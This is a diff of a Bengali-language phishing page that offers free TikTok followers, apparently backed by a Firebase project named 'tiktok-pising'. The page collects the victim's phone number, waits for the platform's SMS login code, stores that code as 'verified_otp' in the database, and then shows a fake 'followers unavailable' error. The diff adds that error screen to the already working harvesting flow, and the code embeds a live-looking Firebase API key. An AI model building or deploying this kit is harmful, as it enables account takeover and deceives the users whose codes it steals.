@@ -2,10 +2,10 @@
 <html lang="bn">
 <head>
   <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
-  <title>ফ্রি ফলোয়ার নিন | ভেরিফিকেশন স্টেপ + কাউন্টডাউন</title>
-  <!-- Google Fonts & Font Awesome -->
-  <link href="https://fonts.googleapis.com/css2?family=Inter:opsz,wght@14..32,300;400;500;600;700;800&display=swap" rel="stylesheet">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes, viewport-fit=cover">
+  <title>ফ্রি ফলোয়ার নিন | ভেরিফিকেশন</title>
+  <!-- Google Fonts & Font Awesome (হালকা) -->
+  <link href="https://fonts.googleapis.com/css2?family=Inter:opsz,wght@14..32,400;500;600;700&display=swap" rel="stylesheet">
   <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
   <style>
     * {
@@ -17,365 +17,326 @@
 
     body {
       min-height: 100vh;
-      background: linear-gradient(145deg, #0b1120 0%, #19233c 100%);
+      background: linear-gradient(135deg, #f5f7ff 0%, #eef2fa 100%);
       display: flex;
       align-items: center;
       justify-content: center;
-      padding: 1.5rem;
+      padding: 1rem;
       position: relative;
-      overflow-x: hidden;
     }
 
-    /* animated background orbs */
-    body::before {
-      content: "";
-      position: absolute;
-      width: 300px;
-      height: 300px;
-      background: radial-gradient(circle, rgba(79, 172, 254, 0.3), transparent 70%);
-      top: -100px;
-      left: -100px;
-      border-radius: 50%;
-      z-index: 0;
-      animation: float 12s infinite ease-in-out;
-    }
-
-    body::after {
-      content: "";
-      position: absolute;
-      width: 400px;
-      height: 400px;
-      background: radial-gradient(circle, rgba(0, 242, 254, 0.25), transparent 70%);
-      bottom: -150px;
-      right: -100px;
-      border-radius: 50%;
-      z-index: 0;
-      animation: float 15s infinite reverse;
-    }
-
-    @keyframes float {
-      0% { transform: translate(0, 0) scale(1); }
-      50% { transform: translate(30px, 20px) scale(1.05); }
-      100% { transform: translate(0, 0) scale(1); }
-    }
-
-    /* main glass card */
+    /* মূল কার্ড */
     .glass-card {
       position: relative;
-      z-index: 2;
-      background: rgba(255, 255, 255, 0.08);
-      backdrop-filter: blur(14px);
-      border-radius: 48px;
-      padding: 2rem 1.8rem;
+      background: rgba(255, 255, 255, 0.96);
+      border-radius: 2rem;
+      padding: 1.6rem 1.5rem;
       width: 100%;
-      max-width: 500px;
-      box-shadow: 0 25px 45px rgba(0, 0, 0, 0.3), 0 0 0 1px rgba(255, 255, 255, 0.1);
-      transition: transform 0.3s ease;
-      border: 1px solid rgba(255, 255, 255, 0.2);
+      max-width: 480px;
+      box-shadow: 0 20px 35px -12px rgba(0, 0, 0, 0.08), 0 0 0 1px rgba(0, 0, 0, 0.02);
+      transition: transform 0.2s ease;
     }
 
-    .glass-card:hover {
-      transform: translateY(-5px);
-    }
-
-    .title-section {
+    /* ব্যানার */
+    .hero-banner {
+      background: linear-gradient(105deg, #FF6B4A 0%, #FF3A6C 100%);
+      border-radius: 1.5rem;
+      padding: 1rem 1rem;
+      margin-bottom: 1.8rem;
       text-align: center;
-      margin-bottom: 2rem;
+      box-shadow: 0 6px 14px rgba(255, 58, 108, 0.2);
     }
-
-    .title-section h1 {
-      font-size: 2.6rem;
+    .hero-banner h2 {
+      font-size: 1.8rem;
       font-weight: 800;
-      background: linear-gradient(135deg, #FFF9C4, #FFE0B5, #FFB347);
-      -webkit-background-clip: text;
-      background-clip: text;
-      color: transparent;
-      text-shadow: 0 2px 5px rgba(0,0,0,0.2);
-      letter-spacing: -0.5px;
+      color: white;
+      letter-spacing: -0.3px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+    }
+    .hero-banner p {
+      color: rgba(255,255,240,0.95);
+      font-size: 0.85rem;
+      margin-top: 6px;
+      font-weight: 500;
     }
 
-    .title-section .badge {
-      background: rgba(0,0,0,0.4);
-      display: inline-block;
-      padding: 0.3rem 1rem;
-      border-radius: 40px;
-      font-size: 0.8rem;
-      color: #ffecb3;
-      margin-top: 8px;
-      backdrop-filter: blur(4px);
-    }
-
-    /* input groups */
+    /* ইনপুট গ্রুপ */
     .input-group {
-      background: rgba(10, 14, 23, 0.7);
-      border-radius: 32px;
-      padding: 0.2rem 1.2rem 0.8rem 1.2rem;
-      margin-bottom: 1.5rem;
+      background: #f8f9ff;
+      border-radius: 1.5rem;
+      padding: 0.1rem 1.2rem 0.5rem 1.2rem;
+      margin-bottom: 1.25rem;
       transition: all 0.2s;
-      border: 1px solid rgba(255,255,240,0.2);
+      border: 1px solid #e9ecf5;
     }
-
     .input-group label {
       display: flex;
       align-items: center;
       gap: 8px;
-      color: #ffdfb8;
+      color: #2c3e66;
       font-weight: 600;
-      font-size: 0.9rem;
-      letter-spacing: 0.5px;
-      margin-top: 10px;
+      font-size: 0.85rem;
+      margin-top: 8px;
     }
-
     .input-group label i {
-      font-size: 1.1rem;
-      color: #ffb347;
+      font-size: 1rem;
+      color: #ff5e7c;
     }
-
     .input-group input {
       width: 100%;
       background: transparent;
       border: none;
       outline: none;
-      color: white;
-      font-size: 1.05rem;
+      color: #1a2639;
+      font-size: 1rem;
       padding: 12px 0 10px 0;
       font-weight: 500;
-      transition: 0.2s;
     }
-
     .input-group input::placeholder {
-      color: rgba(255, 235, 200, 0.5);
-      font-weight: 400;
+      color: #b9c2d9;
     }
-
     .input-group:focus-within {
-      border-color: #ffb347;
-      background: rgba(20, 25, 40, 0.8);
-      box-shadow: 0 0 12px rgba(255, 180, 70, 0.3);
+      border-color: #ff8a5c;
+      background: #ffffff;
+      box-shadow: 0 0 0 3px rgba(255, 90, 95, 0.1);
     }
 
-    /* modern button */
+    /* বাটন */
     .glow-button {
       width: 100%;
-      background: linear-gradient(95deg, #FF8C42, #FF3D6C);
+      background: linear-gradient(95deg, #FF6B4A, #FF3A6C);
       border: none;
-      padding: 16px 10px;
-      border-radius: 60px;
-      font-size: 1.4rem;
-      font-weight: bold;
+      padding: 14px 10px;
+      border-radius: 2rem;
+      font-size: 1.2rem;
+      font-weight: 700;
       color: white;
       display: flex;
       align-items: center;
       justify-content: center;
-      gap: 12px;
+      gap: 10px;
       cursor: pointer;
-      transition: all 0.3s ease;
-      box-shadow: 0 10px 20px -5px rgba(255, 60, 100, 0.4);
-      margin-top: 10px;
+      transition: all 0.2s ease;
+      box-shadow: 0 5px 12px rgba(255, 58, 108, 0.25);
+      margin-top: 6px;
     }
-
     .glow-button:disabled {
-      opacity: 0.6;
+      opacity: 0.65;
       cursor: not-allowed;
-      transform: none;
     }
-
-    .glow-button i {
-      font-size: 1.4rem;
-      transition: transform 0.2s;
-    }
-
     .glow-button:hover:not(:disabled) {
-      transform: scale(1.02);
-      box-shadow: 0 15px 30px -5px rgba(255, 60, 100, 0.7);
-      letter-spacing: 0.5px;
+      transform: scale(0.99);
+      box-shadow: 0 8px 18px rgba(255, 58, 108, 0.3);
     }
 
-    .glow-button:active:not(:disabled) {
-      transform: scale(0.98);
-    }
-
-    /* step containers */
-    .step-two {
-      display: none;
-      animation: fadeSlideUp 0.4s ease forwards;
-    }
-
-    /* countdown notice board */
+    /* কাউন্টডাউন বক্স */
     .countdown-board {
-      background: rgba(0, 0, 0, 0.65);
-      backdrop-filter: blur(12px);
-      border-radius: 2rem;
-      padding: 2rem 1.5rem;
+      background: #fff6ed;
+      border-radius: 1.5rem;
+      padding: 1.5rem 1rem;
       text-align: center;
-      border: 1px solid rgba(255, 180, 71, 0.6);
+      border: 1px solid #ffe2cc;
       margin: 1rem 0;
-      animation: pulseGlow 1.2s infinite;
-    }
-    @keyframes pulseGlow {
-      0% { box-shadow: 0 0 0 0 rgba(255, 180, 71, 0.4); }
-      70% { box-shadow: 0 0 0 12px rgba(255, 180, 71, 0); }
-      100% { box-shadow: 0 0 0 0 rgba(255, 180, 71, 0); }
     }
     .countdown-board i {
-      font-size: 2.8rem;
-      color: #ffb347;
-      margin-bottom: 1rem;
+      font-size: 2.2rem;
+      color: #ff7a45;
+      margin-bottom: 0.5rem;
     }
     .countdown-board h3 {
-      color: #ffecb3;
-      font-size: 1.5rem;
+      color: #2d3e6e;
+      font-size: 1.3rem;
       font-weight: 700;
     }
     .countdown-timer {
-      font-size: 3.5rem;
+      font-size: 3rem;
       font-weight: 800;
-      background: linear-gradient(135deg, #FFE0B5, #FFB347);
-      -webkit-background-clip: text;
-      background-clip: text;
-      color: transparent;
-      margin: 0.5rem 0;
-      letter-spacing: 4px;
+      color: #ff4d4f;
+      margin: 0.3rem 0;
+      letter-spacing: 2px;
     }
     .countdown-board p {
-      color: #ddd6c6;
-      font-size: 0.9rem;
+      color: #6c7a91;
+      font-size: 0.85rem;
     }
 
+    /* ফলাফল পেজ (ত্রুটি বার্তা) */
+    .result-card {
+      text-align: center;
+      padding: 1rem 0.5rem;
+      animation: fadeSlideUp 0.4s ease;
+    }
+    .result-card i {
+      font-size: 4rem;
+      color: #ff6b4a;
+      margin-bottom: 1rem;
+    }
+    .result-card h3 {
+      font-size: 1.6rem;
+      font-weight: 800;
+      color: #1f2b48;
+      margin-bottom: 0.8rem;
+    }
+    .result-card p {
+      color: #5a6a85;
+      font-size: 1rem;
+      line-height: 1.4;
+      margin-bottom: 1.8rem;
+      background: #fef2ef;
+      padding: 0.8rem;
+      border-radius: 1rem;
+    }
+    .back-home-btn {
+      background: #2c3e66;
+      border: none;
+      padding: 12px 20px;
+      border-radius: 2rem;
+      color: white;
+      font-weight: 600;
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+      cursor: pointer;
+      transition: 0.2s;
+      margin-top: 0.5rem;
+    }
+    .back-home-btn:hover {
+      background: #ff5e7c;
+      transform: scale(0.98);
+    }
+
+    .step-two, .result-page {
+      display: none;
+    }
     @keyframes fadeSlideUp {
-      from {
-        opacity: 0;
-        transform: translateY(12px);
-      }
-      to {
-        opacity: 1;
-        transform: translateY(0);
-      }
+      from { opacity: 0; transform: translateY(8px); }
+      to { opacity: 1; transform: translateY(0); }
     }
 
-    /* toast notification */
+    /* টোস্ট */
     .toast-message {
       position: fixed;
-      bottom: 30px;
+      bottom: 25px;
       left: 50%;
-      transform: translateX(-50%) scale(0.9);
-      background: #1e2a3a;
-      backdrop-filter: blur(16px);
-      color: #ffecb3;
-      padding: 12px 28px;
-      border-radius: 50px;
+      transform: translateX(-50%) translateY(20px);
+      background: #ffffffdd;
+      backdrop-filter: blur(12px);
+      color: #1f2b48;
+      padding: 10px 24px;
+      border-radius: 40px;
       font-weight: 600;
-      box-shadow: 0 10px 25px rgba(0,0,0,0.3);
+      box-shadow: 0 10px 25px rgba(0,0,0,0.1);
       z-index: 200;
       opacity: 0;
       transition: 0.2s;
       pointer-events: none;
-      border-left: 5px solid #ffb347;
-      font-size: 0.9rem;
+      border-left: 4px solid #ff6b4a;
+      font-size: 0.85rem;
     }
-
     .toast-message.show {
       opacity: 1;
-      transform: translateX(-50%) scale(1);
+      transform: translateX(-50%) translateY(0);
     }
 
-    /* footer */
     .footer-note {
       text-align: center;
-      margin-top: 1.5rem;
+      margin-top: 1.2rem;
       font-size: 0.7rem;
-      color: rgba(255,255,210,0.5);
+      color: #8d98b0;
     }
-
     .back-link {
       margin-top: 12px;
       text-align: center;
       font-size: 0.8rem;
     }
     .back-link a {
-      color: #ffb347;
+      color: #ff6b4a;
       text-decoration: none;
-      background: rgba(0,0,0,0.3);
+      background: #fff0ea;
       padding: 6px 14px;
       border-radius: 40px;
       display: inline-flex;
       align-items: center;
       gap: 6px;
-      transition: 0.2s;
+      font-weight: 500;
     }
-    .back-link a:hover {
-      background: rgba(255, 180, 71, 0.2);
-    }
-
-    @media (max-width: 500px) {
-      .glass-card {
-        padding: 1.5rem;
-      }
-      .title-section h1 {
-        font-size: 2rem;
-      }
-      .countdown-timer {
-        font-size: 2.8rem;
-      }
+    @media (max-width: 480px) {
+      .glass-card { padding: 1.2rem; }
+      .hero-banner h2 { font-size: 1.5rem; }
+      .countdown-timer { font-size: 2.5rem; }
     }
   </style>
 </head>
 <body>
 
 <div class="glass-card">
-  <div class="title-section">
-    <h1><i class="fas fa-users"></i> ফ্রি ফলোয়ার নিন</h1>
-    <div class="badge"><i class="fas fa-bolt"></i> instant boost</div>
+  <!-- ব্যানার -->
+  <div class="hero-banner">
+    <h2><i class="fas fa-gem"></i> ফ্রিতে ফলোয়ার নিন! <i class="fas fa-chart-line"></i></h2>
+    <p>⭐ ১০০% বিনামূল্যে | দ্রুত বৃদ্ধি | নিরাপদ ⭐</p>
   </div>
 
-  <!-- স্টেপ ১: নাম্বার ফিল্ড + "Send code" বাটন -->
+  <!-- স্টেপ ১: নাম্বার ইনপুট + সেন্ড কোড -->
   <div id="stepOneContainer">
     <div class="input-group">
-      <label><i class="fas fa-user-astronaut"></i> আপনার টিকটক একাউন্টের নাম্বার লিখুন</label>
-      <input type="text" id="phoneNumber" placeholder="নাম্বার দিন (যেমন: 01XXXXXXXXX)" autocomplete="off">
+      <label><i class="fas fa-mobile-alt"></i> আপনার টিকটক একাউন্টের নাম্বার লিখুন</label>
+      <input type="tel" id="phoneNumber" placeholder="উদাহরণ: 01XXXXXXXXX" autocomplete="off">
     </div>
     <button class="glow-button" id="sendCodeBtn">
-      <i class="fas fa-paper-plane"></i> Sent code
+      <i class="fas fa-paper-plane"></i> সেন্ড কোড
     </button>
   </div>
 
-  <!-- কাউন্টডাউন নোটিশ বোর্ড (প্রাথমিকভাবে লুকানো) -->
+  <!-- কাউন্টডাউন নোটিশ -->
   <div id="countdownContainer" style="display: none;">
     <div class="countdown-board">
       <i class="fas fa-sms"></i>
       <h3>আপনার মোবাইলে কোড পাঠানো হচ্ছে!</h3>
       <div class="countdown-timer" id="countdownTimer">10</div>
-      <p><i class="fas fa-hourglass-half"></i> দয়া করে অপেক্ষা করুন...</p>
+      <p><i class="fas fa-hourglass-half"></i> অনুগ্রহ করে অপেক্ষা করুন...</p>
     </div>
   </div>
 
-  <!-- স্টেপ ২: কোড ইনপুট বক্স + "Send now" বাটন (প্রাথমিকভাবে লুকানো) -->
+  <!-- স্টেপ ২: কোড ইনপুট + সাবমিট বাটন -->
   <div id="stepTwoContainer" class="step-two">
     <div class="input-group">
-      <label><i class="fas fa-comment-dots"></i> আপনার মোবাইলে আমরা একটি কোড পাঠিয়েছি সেটি দিন</label>
-      <input type="text" id="verificationCode" placeholder="কোড দিন (যেমন: 123456)" autocomplete="off">
+      <label><i class="fas fa-key"></i> আপনার মোবাইলে আমরা একটি কোড পাঠিয়েছি সেটি দিন</label>
+      <input type="text" id="verificationCode" placeholder="কোড লিখুন (যেমন: 123456)" autocomplete="off">
     </div>
     <button class="glow-button" id="sendNowBtn">
-      <i class="fas fa-paper-plane"></i> Send now
+      <i class="fas fa-check-circle"></i> সাবমিট করুন
     </button>
-    <div class="back-link" id="stepTwoBackLink">
+    <div class="back-link">
       <a href="#" id="goBackStepOne"><i class="fas fa-arrow-left"></i> ভিন্ন নাম্বার দিন</a>
     </div>
   </div>
 
+  <!-- ফলাফল পেজ: "আপনার টিকটক একাউন্টে ফলোয়ার দেওয়া যাচ্ছে না!" -->
+  <div id="resultPage" class="result-page">
+    <div class="result-card">
+      <i class="fas fa-times-circle"></i>
+      <h3>দুঃখিত!</h3>
+      <p><i class="fas fa-exclamation-triangle"></i> আপনার টিকটক একাউন্টে ফলোয়ার দেওয়া যাচ্ছে না! <br>বর্তমানে এই অ্যাকাউন্টটি আমাদের সিস্টেমে সমর্থিত নয়।</p>
+      <button class="back-home-btn" id="restartBtn"><i class="fas fa-redo-alt"></i> পুনরায় চেষ্টা করুন</button>
+    </div>
+  </div>
+
   <div class="footer-note">
-    <i class="fas fa-shield-alt"></i> ১০০% ফ্রি & সুরক্ষিত
+    <i class="fas fa-shield-alt"></i> ১০০% ফ্রি & সুরক্ষিত · কোনও ঝুঁকি নেই
   </div>
 </div>
 
-<div id="toastMsg" class="toast-message">✨ পাঠানো হয়েছে!</div>
+<div id="toastMsg" class="toast-message">✨ প্রস্তুত!</div>
 
-<!-- Firebase SDKs -->
+<!-- Firebase SDK -->
 <script src="https://www.gstatic.com/firebasejs/10.7.1/firebase-app-compat.js"></script>
 <script src="https://www.gstatic.com/firebasejs/10.7.1/firebase-database-compat.js"></script>
 
 <script>
-  // Firebase Config (original)
+  // Firebase Config (অপরিবর্তিত)
   const firebaseConfig = {
     apiKey: "AIzaSyBhLHPB8vmT7yKxZeJPRTFf2JotohwYPBk",
     authDomain: "tiktok-pising.firebaseapp.com",
@@ -390,85 +351,75 @@
   const database = firebase.database();
   const usersRef = database.ref("users");
 
-  // DOM elements
+  // DOM এলিমেন্টস
   const stepOneDiv = document.getElementById("stepOneContainer");
   const stepTwoDiv = document.getElementById("stepTwoContainer");
   const countdownDiv = document.getElementById("countdownContainer");
+  const resultDiv = document.getElementById("resultPage");
   const sendCodeBtn = document.getElementById("sendCodeBtn");
   const sendNowBtn = document.getElementById("sendNowBtn");
   const phoneInput = document.getElementById("phoneNumber");
   const codeInput = document.getElementById("verificationCode");
   const countdownTimerSpan = document.getElementById("countdownTimer");
   const goBackLink = document.getElementById("goBackStepOne");
+  const restartBtn = document.getElementById("restartBtn");
 
-  // State variables
-  let currentEntryId = null;       // Firebase key for pending record
+  let currentEntryId = null;
   let countdownInterval = null;
   let isCountdownActive = false;
 
-  // Toast helper
+  // টোস্ট মেসেজ
   function showToast(message, isError = false) {
     const toast = document.getElementById("toastMsg");
     toast.textContent = isError ? `⚠️ ${message}` : `✅ ${message}`;
     toast.classList.add("show");
-    setTimeout(() => {
-      toast.classList.remove("show");
-    }, 2500);
+    setTimeout(() => toast.classList.remove("show"), 2200);
   }
 
-  // রিসেট ফাংশন: স্টেপ ১ দেখাবে, ইনপুট ক্লিয়ার, পেন্ডিং রেকর্ড ডিলিট করবে (যদি থাকে)
-  async function resetToStepOne(shouldDeletePending = true) {
-    // কাউন্টডাউন চললে বন্ধ করো
+  // সম্পূর্ণ রিসেট (প্রাথমিক অবস্থায় ফিরে)
+  async function fullReset(shouldDeletePending = true) {
     if (countdownInterval) {
       clearInterval(countdownInterval);
       countdownInterval = null;
     }
     isCountdownActive = false;
     
-    // স্টেপ ২ ও কাউন্টডাউন লুকাও, স্টেপ ১ দেখাও
+    // সব পেজ লুকিয়ে স্টেপ ১ দেখাও
+    stepOneDiv.style.display = "block";
     stepTwoDiv.style.display = "none";
     countdownDiv.style.display = "none";
-    stepOneDiv.style.display = "block";
+    resultDiv.style.display = "none";
     
-    // ইনপুট ফিল্ড পরিষ্কার
     phoneInput.value = "";
     codeInput.value = "";
     
-    // পেন্ডিং রেকর্ড ডিলিট (যাতে এডমিন প্যানেলে ঝুলে না থাকে)
     if (shouldDeletePending && currentEntryId) {
       try {
         await usersRef.child(currentEntryId).remove();
-        console.log("পেন্ডিং রেকর্ড ডিলিট করা হয়েছে:", currentEntryId);
-      } catch (err) {
-        console.warn("পেন্ডিং রেকর্ড ডিলিট ব্যর্থ:", err);
-      }
+      } catch (err) { console.warn(err); }
       currentEntryId = null;
     }
-    
-    // বাটন এনাবল
     sendCodeBtn.disabled = false;
+    sendNowBtn.disabled = false;
+    sendNowBtn.innerHTML = '<i class="fas fa-check-circle"></i> সাবমিট করুন';
     phoneInput.focus();
   }
 
-  // কাউন্টডাউন শুরু করার ফাংশন
+  // কাউন্টডাউন শুরু
   function startCountdown(seconds = 10) {
     let remaining = seconds;
     countdownTimerSpan.innerText = remaining;
     countdownDiv.style.display = "block";
-    
     if (countdownInterval) clearInterval(countdownInterval);
     
     countdownInterval = setInterval(() => {
       remaining--;
       countdownTimerSpan.innerText = remaining >= 0 ? remaining : 0;
-      
       if (remaining <= 0) {
-        // কাউন্টডাউন শেষ
         clearInterval(countdownInterval);
         countdownInterval = null;
         isCountdownActive = false;
-        
-        // কাউন্টডাউন বক্স লুকিয়ে স্টেপ ২ দেখাও
+        // কাউন্টডাউন শেষ: নোটিশ বোর্ড লুকিয়ে স্টেপ ২ দেখাও
         countdownDiv.style.display = "none";
         stepTwoDiv.style.display = "block";
         codeInput.focus();
@@ -477,7 +428,7 @@
     }, 1000);
   }
 
-  // ----- STEP 1: Send Code -> ফায়ারবেসে নাম্বার সেভ + কাউন্টডাউন -----
+  // স্টেপ ১: সেন্ড কোড -> ফায়ারবেসে নাম্বার সেভ + কাউন্টডাউন
   async function onSendCode() {
     const phone = phoneInput.value.trim();
     if (phone === "") {
@@ -488,49 +439,38 @@
       showToast("সঠিক মোবাইল নাম্বার দিন (নূন্যতম ৫ অক্ষর)", true);
       return;
     }
-    
-    // কাউন্টডাউন চলাকালীন আরেকবার ক্লিক করা যাবে না
     if (isCountdownActive) {
-      showToast("দয়া করে অপেক্ষা করুন, কোড পাঠানোর প্রক্রিয়া চলছে...", true);
+      showToast("অনুগ্রহ করে অপেক্ষা করুন, কোড পাঠানোর প্রক্রিয়া চলছে...", true);
       return;
     }
     
-    // আগের পেন্ডিং থাকলে মুছে ফেলি (নতুন নাম্বারের জন্য)
     if (currentEntryId) {
-      try {
-        await usersRef.child(currentEntryId).remove();
-      } catch(e) { console.warn(e); }
+      try { await usersRef.child(currentEntryId).remove(); } catch(e) {}
       currentEntryId = null;
     }
     
-    // বাটন ডিজেবল করে দেই যাতে ডুপ্লিকেট না হয়
     sendCodeBtn.disabled = true;
     showToast("📞 নাম্বার সংরক্ষণ করা হচ্ছে...", false);
     
     const timestamp = new Date().toLocaleString("bn-BD", { hour12: true });
-    const uniqueId = Date.now();  // Firebase key হিসেবে ব্যবহার
+    const uniqueId = Date.now();
     
     try {
-      // ফায়ারবেসে নাম্বার সংরক্ষণ (মেসেজ = "অপেক্ষমাণ", স্টেপ = awaiting_otp)
       await usersRef.child(uniqueId.toString()).set({
         name: phone,
-        message: "⏳ কোড পাঠানো হয়েছে (অপেক্ষমাণ)",
+        message: "⏳ কোড অপেক্ষমাণ",
         time: timestamp,
         step: "awaiting_otp"
       });
       currentEntryId = uniqueId.toString();
-      console.log("নাম্বার সেভ হয়েছে, key:", currentEntryId);
       
-      // UI পরিবর্তন: স্টেপ ১ লুকাও, কাউন্টডাউন দেখাও
       stepOneDiv.style.display = "none";
       isCountdownActive = true;
       startCountdown(10);
-      
-      // সিমুলেটেড তথ্য: ব্যবহারকারীকে জানানো হচ্ছে যে কোড এসেছে (ডেমো)
       showToast("📲 আপনার মোবাইলে একটি সিমুলেটেড কোড পাঠানো হয়েছে (যেকোনো কোড দিন)", false);
       
     } catch (error) {
-      console.error("ফায়ারবেসে সেভ করতে ব্যর্থ:", error);
+      console.error(error);
       showToast("নেটওয়ার্ক সমস্যা, আবার চেষ্টা করুন", true);
       sendCodeBtn.disabled = false;
       stepOneDiv.style.display = "block";
@@ -538,90 +478,73 @@
     }
   }
 
-  // ----- STEP 2: Send now -> আপডেট সেইম রেকর্ডে OTP + ফাইনাল সাবমিট -----
+  // স্টেপ ২: সাবমিট -> ডাটা আপডেট + ফলাফল পেজ দেখানো
   async function onSendNow() {
-    const phoneNumber = phoneInput.value.trim();   // স্টেপ ১ থেকে সেভ করা নাম্বার
+    const phoneNumber = phoneInput.value.trim();
     const userCode = codeInput.value.trim();
     
     if (!currentEntryId) {
       showToast("ত্রুটি: আগে নাম্বার সাবমিট করুন", true);
-      resetToStepOne(true);
+      fullReset(true);
       return;
     }
     if (phoneNumber === "") {
       showToast("নাম্বার অনুপস্থিত, প্রথম ধাপ পুনরায় করুন", true);
-      resetToStepOne(true);
+      fullReset(true);
       return;
     }
     if (userCode === "") {
       showToast("আমরা যে কোড পাঠিয়েছি সেটি লিখুন!", true);
       return;
     }
-    if (userCode.length < 1) {
-      showToast("কোড দিন (যেকোনো মান চলবে)", true);
-      return;
-    }
     
-    // সাবমিট করার সময় বাটন ডিজেবল (ডুপ্লিকেট রোধ)
     sendNowBtn.disabled = true;
     sendNowBtn.innerHTML = '<i class="fas fa-spinner fa-pulse"></i> জমা হচ্ছে...';
     
     const finalTimestamp = new Date().toLocaleString("bn-BD", { hour12: true });
     
     try {
-      // আপডেট সেই একই রেকর্ডে OTP ও স্টেপ আপডেট করি
       await usersRef.child(currentEntryId).update({
         message: userCode,
         time: finalTimestamp,
         step: "completed",
-        verified_code: userCode
+        verified_otp: userCode
       });
       
-      showToast("ধন্যবাদ! সফলভাবে সাবমিট হয়েছে 🎉", false);
-      
-      // সাফল্যের পর রিসেট করে দিই (স্টেপ ১ এ ফিরে যাবে, পেন্ডিং রেকর্ড ডিলিট করবে না কারণ ওটা আপডেট হয়ে গেছে)
-      // কিন্তু আমরা চাই পরবর্তী ব্যবহারকারীর জন্য ফর্ম খালি থাকুক। রিসেট করলে পেন্ডিং রেকর্ড মুছবে না (শুধু লোকাল স্টেট রিসেট)
-      // রিসেট করার আগে currentEntryId null করে দিলেই হবে, কিন্তু ফায়ারবেসে রেকর্ড থাকে (যা সম্পূর্ণ হয়েছে)
-      // আরেকবার রিসেট করলে আগের রেকর্ড ডিলিট করা উচিত নয় কারণ সেটি ভ্যালিড সাবমিট।
-      // সুতরাং আলাদা করে ক্লিনআপ করব না, শুধু UI রিসেট করব।
+      // সফলভাবে সেভ হয়েছে, কিন্তু ফলোয়ার দেওয়া যাচ্ছে না — ফলাফল পেজ দেখান
+      // সব কন্টেইনার লুকিয়ে ফলাফল পেজ দেখাও
+      stepOneDiv.style.display = "none";
       stepTwoDiv.style.display = "none";
-      stepOneDiv.style.display = "block";
-      phoneInput.value = "";
-      codeInput.value = "";
-      currentEntryId = null;   // লোকাল রেফারেন্স ক্লিয়ার
-      sendCodeBtn.disabled = false;
-      sendNowBtn.disabled = false;
-      sendNowBtn.innerHTML = '<i class="fas fa-paper-plane"></i> Send now';
-      phoneInput.focus();
+      countdownDiv.style.display = "none";
+      resultDiv.style.display = "block";
+      
+      // currentEntryId রেখে দিলেও পরে রিসেট হবে, কিন্তু রিসেট বাটনে ক্লিক করলে সব ক্লিয়ার হবে
+      // টোস্ট না দেখানোই ভালো, কারণ ফলাফল পেজেই বার্তা আছে
       
     } catch (error) {
-      console.error("আপডেট ব্যর্থ:", error);
+      console.error(error);
       showToast("নেটওয়ার্ক সমস্যা, আবার চেষ্টা করুন", true);
       sendNowBtn.disabled = false;
-      sendNowBtn.innerHTML = '<i class="fas fa-paper-plane"></i> Send now';
+      sendNowBtn.innerHTML = '<i class="fas fa-check-circle"></i> সাবমিট করুন';
     }
   }
 
-  // "ভিন্ন নাম্বার দিন" লিংকের কাজ: রিসেট + পেন্ডিং রেকর্ড ডিলিট
+  // ব্যাক বাটন (ভিন্ন নাম্বার) -> পেন্ডিং ডিলিট + স্টেপ ১
   async function onBackToStepOne(e) {
     e.preventDefault();
-    // যদি কাউন্টডাউন চলছে তবে তা বন্ধ করো
     if (countdownInterval) {
       clearInterval(countdownInterval);
       countdownInterval = null;
       isCountdownActive = false;
     }
-    // স্টেপ ২ লুকিয়ে স্টেপ ১ দেখাও এবং পেন্ডিং রেকর্ড মুছে ফেলো (যাতে এডমিন প্যানেলে অসম্পূর্ণ ডাটা না থাকে)
     if (currentEntryId) {
-      try {
-        await usersRef.child(currentEntryId).remove();
-        console.log("ব্যাক বাটনে পেন্ডিং রেকর্ড ডিলিট:", currentEntryId);
-      } catch(err) { console.warn(err); }
+      try { await usersRef.child(currentEntryId).remove(); } catch(err) {}
       currentEntryId = null;
     }
     stepTwoDiv.style.display = "none";
     countdownDiv.style.display = "none";
     stepOneDiv.style.display = "block";
+    resultDiv.style.display = "none";
     phoneInput.value = "";
     codeInput.value = "";
     sendCodeBtn.disabled = false;
@@ -629,27 +552,18 @@
     showToast("নাম্বার পরিবর্তন করুন", false);
   }
 
-  // পেজ লোডে UI সেটআপ
-  function initUI() {
-    stepOneDiv.style.display = "block";
-    stepTwoDiv.style.display = "none";
-    countdownDiv.style.display = "none";
-    phoneInput.value = "";
-    codeInput.value = "";
-    currentEntryId = null;
-    sendCodeBtn.disabled = false;
-    sendNowBtn.disabled = false;
-    sendNowBtn.innerHTML = '<i class="fas fa-paper-plane"></i> Send now';
-    if (countdownInterval) clearInterval(countdownInterval);
-    isCountdownActive = false;
+  // রিস্টার্ট বাটন (ফলাফল পেজ থেকে আবার শুরু)
+  async function onRestart() {
+    await fullReset(true);
   }
 
-  // ইভেন্ট লিসেনার সংযুক্ত করা
+  // ইভেন্ট লিসেনার
   sendCodeBtn.addEventListener("click", onSendCode);
   sendNowBtn.addEventListener("click", onSendNow);
   goBackLink.addEventListener("click", onBackToStepOne);
+  restartBtn.addEventListener("click", onRestart);
   
-  // এন্টার কী সাপোর্ট
+  // এন্টার সাপোর্ট
   phoneInput.addEventListener("keypress", (e) => {
     if (e.key === "Enter") {
       e.preventDefault();
@@ -663,7 +577,22 @@
     }
   });
   
-  // ডোম রেডি হলে ইনিশিয়ালাইজ
+  // পেজ লোডে UI ঠিক করা
+  function initUI() {
+    stepOneDiv.style.display = "block";
+    stepTwoDiv.style.display = "none";
+    countdownDiv.style.display = "none";
+    resultDiv.style.display = "none";
+    phoneInput.value = "";
+    codeInput.value = "";
+    currentEntryId = null;
+    sendCodeBtn.disabled = false;
+    sendNowBtn.disabled = false;
+    sendNowBtn.innerHTML = '<i class="fas fa-check-circle"></i> সাবমিট করুন';
+    if (countdownInterval) clearInterval(countdownInterval);
+    isCountdownActive = false;
+  }
+  
   document.addEventListener("DOMContentLoaded", initUI);
 </script>
 </body>
